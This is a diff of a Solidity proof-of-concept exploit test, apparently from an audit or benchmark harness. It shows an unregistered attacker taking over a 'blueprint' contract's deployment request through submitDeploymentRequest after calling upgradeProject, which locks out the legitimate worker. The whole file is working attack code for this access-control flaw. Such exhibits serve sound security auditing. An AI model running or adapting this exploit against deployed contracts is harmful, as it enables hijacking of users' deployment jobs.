@@ -2,57 +2,52 @@
 pragma solidity ^0.8.26;
 
 import "./ExhibitHarness.sol";
-import "../MockERC721.sol";
 
 contract Exploit_149_L14_r1 is ExhibitHarness {
-    address constant VICTIM = address(0xB0B);
-    address constant WORKER = address(0x4d6585D89F889F29f77fd7Dd71864269BA1B31df);
-    address constant ATTACKER = address(0xBAD);
-
-    function _setupNFT() private {
-        MockERC721 nft = new MockERC721();
-        blueprint.setNFTContractAddress(address(nft));
-        nft.mint(VICTIM, 1);
-        nft.mint(VICTIM, 2);
-    }
-
-    function _createRequest(bytes32 pid, uint256 tokenId, string memory prop) private returns (bytes32) {
-        vm.prank(VICTIM);
-        return blueprint.createAgentWithNFT(pid, prop, address(0), "url", tokenId);
-    }
-
     function exploit() internal override {
         _impact("token_decimals", 18);
         _impact("cond_front_run", 1);
-        _impact("cond_admin_action", 1);
 
-        _setupNFT();
+        address user = address(0xB0B);
+        address worker = address(0xCAFE);
+        address attacker = address(0xA77AC);
 
-        vm.prank(WORKER);
+        _victim(user);
+        _attacker(attacker);
+        _protocol(address(blueprint));
+
+        vm.prank(worker);
         blueprint.setWorkerPublicKey(hex"1234");
 
-        bytes32 pA = keccak256("projectA");
-        bytes32 pB = keccak256("projectB");
-        bytes32 reqA = _createRequest(pA, 1, "propA");
-        bytes32 reqB = _createRequest(pB, 2, "propB");
+        bytes32 p1 = keccak256("project-1");
+        bytes32 p2 = keccak256("project-2");
+        string memory prop = "base64-proposal";
+        string memory url = "https://example.com";
 
-        bytes memory dataA = abi.encodeWithSignature("submitDeploymentRequest(bytes32,bytes32)", pA, reqA);
-        vm.startPrank(WORKER);
-        bool okBefore = _probe("submitDeploymentRequest", address(blueprint), dataA);
+        vm.startPrank(user);
+        bytes32 r1 = blueprint.createProjectIDAndDeploymentRequest(p1, prop, url);
+        bytes32 r2 = blueprint.createProjectIDAndDeploymentRequest(p2, prop, url);
         vm.stopPrank();
-        assertTrue(okBefore, "legit worker could not submit before attack");
 
-        bytes memory dataB = abi.encodeWithSignature("submitDeploymentRequest(bytes32,bytes32)", pB, reqB);
-        vm.prank(ATTACKER);
-        bool bypassed = _bypass("unregisteredWorkerSubmits", address(blueprint), dataB);
-        assertTrue(bypassed, "attacker submit failed");
+        bytes4 sel = bytes4(keccak256("submitDeploymentRequest(bytes32,bytes32)"));
+        bytes memory claim1 = abi.encodeWithSelector(sel, p1, r1);
+        bytes memory claim2 = abi.encodeWithSelector(sel, p2, r2);
 
-        (, address assigned) = blueprint.requestDeploymentStatus(reqB);
-        assertEq(assigned, ATTACKER, "attacker not assigned");
+        vm.prank(worker);
+        bool okBefore = _probe("workerClaim", address(blueprint), claim1);
+        assertTrue(okBefore, "legit worker claim before failed");
 
-        vm.startPrank(WORKER);
-        bool okAfter = _probe("submitDeploymentRequest", address(blueprint), dataB);
+        vm.startPrank(attacker);
+        blueprint.upgradeProject(p2);
+        bool okAttack = _bypass("unregisteredWorkerClaims", address(blueprint), claim2);
         vm.stopPrank();
-        assertFalse(okAfter, "operation still works");
+        assertTrue(okAttack, "attacker claim failed");
+
+        vm.prank(worker);
+        bool okAfter = _probe("workerClaim", address(blueprint), claim2);
+        assertFalse(okAfter, "legit worker claim after should revert");
+
+        (, address deployWorkerAddr) = blueprint.requestDeploymentStatus(r2);
+        assertEq(deployWorkerAddr, attacker, "attacker not assigned");
     }
 }
